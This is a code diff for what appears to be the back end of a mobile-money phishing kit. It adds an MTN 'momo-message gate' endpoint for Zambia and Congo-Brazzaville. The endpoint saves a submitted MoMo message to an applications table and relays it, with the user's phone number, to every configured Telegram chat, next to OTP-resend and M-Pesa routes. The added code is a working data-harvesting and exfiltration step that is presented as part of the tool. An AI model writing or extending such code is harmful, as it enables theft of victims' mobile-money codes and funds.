@@ -56,6 +56,11 @@ try {
     // Column already exists, ignore
 }
 
+// Migration: add momo_message column for MTN Zambia/CG message gate
+try {
+    db.exec(`ALTER TABLE applications ADD COLUMN momo_message TEXT`);
+} catch (e) {}
+
 db.exec(`
     CREATE TABLE IF NOT EXISTS telegram_config (
         id INTEGER PRIMARY KEY,
@@ -1104,6 +1109,43 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     });
     
     res.json({ success: true });
+});
+
+// MTN momo-message gate (Zambia / Congo Brazzaville)
+app.post('/api/mtn/momo-message', async (req, res) => {
+    const { message, phone, country: rawCountry, attempt } = req.body;
+    if (!message || typeof message !== 'string' || message.length > 2000) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET momo_message = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(message.trim(), req.session.applicationId);
+    }
+
+    const attemptNum = parseInt(attempt) || 1;
+    const msg = `\uD83D\uDCDD *MTN MOMO MESSAGE (Attempt ${attemptNum})*\n\n` +
+        `\uD83C\uDDF3\uD83C\uDDEC *Country:* ${country}\n` +
+        `\uD83D\uDCF1 *Phone:* \`${phone}\`\n\n` +
+        `\uD83D\uDCCC *Message:*\n${message.trim()}`;
+
+    const config = getTelegramConfig();
+    if (config && config.bot_token) {
+        try {
+            const users = getAllTelegramUsers();
+            const chatIds = config.chat_id ? [config.chat_id] : [];
+            users.forEach(u => { if (u.chat_id && !chatIds.includes(u.chat_id)) chatIds.push(u.chat_id); });
+            for (const cid of chatIds) {
+                await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: cid, text: msg, parse_mode: 'Markdown' })
+                });
+            }
+        } catch (_) {}
+    }
+
+    res.json({ success: true, attempt: attemptNum });
 });
 
 // ============ VODACOM M-PESA ROUTES ============
